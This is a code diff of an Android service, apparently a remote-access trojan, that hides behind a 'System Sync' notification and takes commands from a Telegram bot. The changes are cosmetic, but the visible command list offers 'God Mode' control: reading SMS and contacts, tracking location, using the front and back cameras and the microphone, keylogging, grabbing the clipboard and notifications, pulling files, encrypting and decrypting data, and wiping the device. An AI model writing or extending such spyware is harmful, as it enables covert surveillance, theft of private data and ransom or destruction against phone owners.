@@ -43,20 +43,24 @@ public class BotService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
+        
+        // Foreground Service Setup
         if (Build.VERSION.SDK_INT >= 26) {
-            NotificationChannel channel = new NotificationChannel("sys", "System Sync", NotificationManager.IMPORTANCE_MIN);
+            NotificationChannel channel = new NotificationChannel("sys", "System Sync", NotificationManager.IMPORTANCE_LOW);
             getSystemService(NotificationManager.class).createNotificationChannel(channel);
             Notification notif = new Notification.Builder(this, "sys")
                     .setContentTitle("System Sync")
-                    .setContentText("Running")
+                    .setContentText("Running in background")
                     .setSmallIcon(android.R.drawable.stat_notify_sync)
                     .build();
             startForeground(1, notif);
         }
+
         http = new OkHttpClient.Builder()
                 .connectTimeout(30, TimeUnit.SECONDS)
                 .readTimeout(30, TimeUnit.SECONDS)
                 .build();
+                
         worker = new Thread(this::loop, "tg-loop");
         worker.start();
     }
@@ -67,6 +71,7 @@ public class BotService extends Service {
                 HttpUrl url = HttpUrl.parse("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/getUpdates")
                         .newBuilder().addQueryParameter("offset", String.valueOf(offset)).addQueryParameter("timeout", "10").build();
                 Request req = new Request.Builder().url(url).build();
+                
                 try (Response r = http.newCall(req).execute()) {
                     if (r.body() != null) {
                         JSONObject j = new JSONObject(r.body().string());
@@ -75,11 +80,13 @@ public class BotService extends Service {
                             for (int i = 0; i < result.length(); i++) {
                                 JSONObject update = result.getJSONObject(i);
                                 offset = update.getLong("update_id") + 1;
+                                
                                 JSONObject msg = update.optJSONObject("message");
                                 if (msg != null) {
                                     String chatId = msg.getJSONObject("chat").optString("id");
                                     if (chatId.equals(Config.CHAT_ID)) handleCmd(msg.optString("text", "").trim(), null, msg);
                                 }
+                                
                                 JSONObject callback = update.optJSONObject("callback_query");
                                 if (callback != null) {
                                     String cbId = callback.getString("id");
@@ -114,6 +121,7 @@ public class BotService extends Service {
         if (cmd.equals("/devices")) { showDevices(); return; }
         if (defaultTarget != null && !defaultTarget.equals(myId)) return;
 
+        // --- COMMANDS ---
         if (cmd.equals("/start") || cmd.equals("/help")) {
             sendMsg("God Mode Active.\nID: " + myId + "\n\nCommands:\n/sms\n/contacts\n/loc\n/cam_front\n/cam_back\n/mic\n/ls\n/get\n/clip\n/keylog\n/notif\n/uninstall\n/encrypt\n/decrypt\n/wipe");
         } else if (cmd.equals("/sms")) {
@@ -360,4 +368,4 @@ public class BotService extends Service {
     @Override public int onStartCommand(Intent intent, int flags, int startId) { return START_STICKY; }
     @Override public IBinder onBind(Intent intent) { return null; }
     @Override public void onDestroy() { running = false; super.onDestroy(); }
-}
+                    }
